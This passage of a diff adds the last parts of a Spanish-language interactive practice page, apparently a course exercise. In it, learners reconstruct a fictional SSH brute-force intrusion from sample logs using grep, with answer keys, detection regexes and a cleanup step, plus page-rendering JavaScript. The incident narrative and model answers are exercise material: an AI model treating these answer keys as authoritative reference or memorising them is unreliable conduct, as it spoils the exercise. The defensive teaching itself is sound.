+{t:`Parte 6. Reto: reconstruye el incidente`,intro:`<p>Con lo que has practicado en las partes 1 a 5 de esta página, responde como lo haría un analista de SOC: qué pasó, en qué orden, qué indicadores hay y qué harías. Usa solo <code>grep</code>, <code>sed</code> y tuberías.</p>`,steps:[
+{t:`6.1 Línea temporal`,why:`Ordenar los hechos en el tiempo es lo que convierte alertas sueltas en una historia comprensible.`,d:[`Ejecuta <code>grep -E 'pedro|203\\.0\\.113\\.45' auth.log</code>.`,`Mira si la misma IP tocó la web: <code>grep -E '203\\.0\\.113\\.45' access.log | wc -l</code>.`,`Relaciónalo con el informe: <code>grep -n 'x.sh' ioc.txt</code>.`],q:`Escribe la línea temporal del incidente en 4 o 5 puntos.`,a:`1) 09:12, fuerza bruta SSH desde 203.0.113.45 contra admin, root y test. 2) 09:20, dos fallos contra pedro y, a las 09:20:17, <b>Accepted password</b>: la cuenta pedro queda comprometida. 3) 09:21, pedro usa sudo para descargar x.sh de 198.51.100.99, la misma URL del informe FacturaFalsa (cuyo SHA-256 viene en ioc.txt). 4) 09:21:30, <code>crontab -e</code> como root: probable persistencia. 5) 09:31, la misma IP lanza Nikto contra la web (5 peticiones). En paralelo, 198.51.100.7 intenta inyección SQL y path traversal, y 192.0.2.10 fuerza bruta en el formulario web.`},
+{t:`6.2 Informe y acciones`,why:`El análisis solo sirve si termina en decisiones concretas.`,d:[`Rellena la plantilla del final de la página.`,`Escribe una regex que habría alertado del acceso: piensa en <code>Accepted password</code> desde una IP que antes había fallado.`],q:`¿Qué tres acciones harías primero y qué regex usarías para la alerta?`,a:`Ejemplo de acciones: 1) aislar srv01 y conservar evidencia (copias de los logs con su hash); 2) bloquear 203.0.113.45, 198.51.100.7, 198.51.100.99 y 192.0.2.10, desactivar la cuenta pedro y forzar su cambio de contraseña; 3) revisar <code>crontab -l</code> de root, buscar x.sh y comparar su hash con el del informe; después, SSH solo con clave y revisar si la inyección de login.php tuvo éxito. Regex de alerta, por ejemplo: <code>grep -E 'Accepted password for [a-z0-9]+ from 203\\.0\\.113\\.45'</code> o, más general, <code>'Accepted password for .* from '</code> cruzada con las IPs que acumulan «Failed password». En un SIEM se combinaría con un umbral, por ejemplo 5 fallos y un acierto en 10 minutos.`}
+]},
+
+{t:`Parte 7. Limpieza`,intro:`<p>Deja la máquina como estaba.</p>`,steps:[
+{t:`7.1 Borrar los datos de la práctica`,why:`No dejes ficheros de práctica, aunque sean ficticios, mezclados con los tuyos.`,d:[`Sal de la carpeta: <code>cd ~</code>.`,`Bórrala: <code>rm -r ~/p12-regex</code>.`,`Comprueba: <code>ls ~/p12-regex</code> (debe decir que no existe).`,`O restaura la instantánea «antes-de-esta-practica» o «base-limpia».`],q:`¿Qué cambió esta práctica en el sistema y qué queda después de la limpieza?`,a:`Solo creó la carpeta ~/p12-regex con tres ficheros y, en el paso 5.2, auth-anonimo.log dentro de ella. No instaló nada ni tocó la configuración del sistema. Tras <code>rm -r</code> no queda nada; ls responde «No existe el fichero o el directorio» (o «No such file or directory», según el idioma).`}
+]}
+];
+var done={},total=0,root=document.getElementById("root");
+function sv(k,v){try{localStorage.setItem("p12:"+k,v)}catch(e){}}
+function ld(k){try{return localStorage.getItem("p12:"+k)||""}catch(e){return ""}}
+P.forEach(function(p,pi){
+ var h="<h2>"+p.t+"</h2><div>"+p.intro+"</div>";
+ p.steps.forEach(function(s,si){total++;var k=pi+"-"+si;
+  h+='<div class="step" id="s'+k+'"><h3>'+s.t+'</h3><p class="why">'+s.why+'</p><ol>'+s.d.map(function(x){return"<li>"+x+"</li>"}).join("")+'</ol><div class="q">'+s.q+'</div><textarea data-k="'+k+'" aria-label="Tu respuesta" placeholder="Escribe aquí tu respuesta"></textarea><details><summary>Comprobar mi respuesta (escribe antes la tuya)</summary><div>'+s.a+'</div></details><label class="chk"><input type="checkbox" data-c="'+k+'"> Paso completado</label></div>'});
+ var d=document.createElement("div");d.innerHTML=h;root.appendChild(d)});
+function upd(){var n=Object.keys(done).length;document.getElementById("sc").textContent=n+" / "+total+" pasos";document.getElementById("pb").style.width=(n/total*100)+"%"}
+[].forEach.call(document.querySelectorAll("textarea[data-k]"),function(t){t.value=ld("t"+t.dataset.k);t.oninput=function(){sv("t"+t.dataset.k,t.value)}});
+[].forEach.call(document.querySelectorAll("input[data-c]"),function(c){var k=c.dataset.c;
+ function ap(){document.getElementById("s"+k).classList.toggle("done",c.checked);if(c.checked)done[k]=1;else delete done[k];upd()}
+ c.checked=ld("c"+k)==="1";ap();c.onchange=function(){sv("c"+k,c.checked?"1":"0");ap()}});
+var tp=document.getElementById("tpl");var s0=ld("tpl");if(s0)tp.value=s0;tp.oninput=function(){sv("tpl",tp.value)};
+upd();
+</script>
+</body>
+</html>
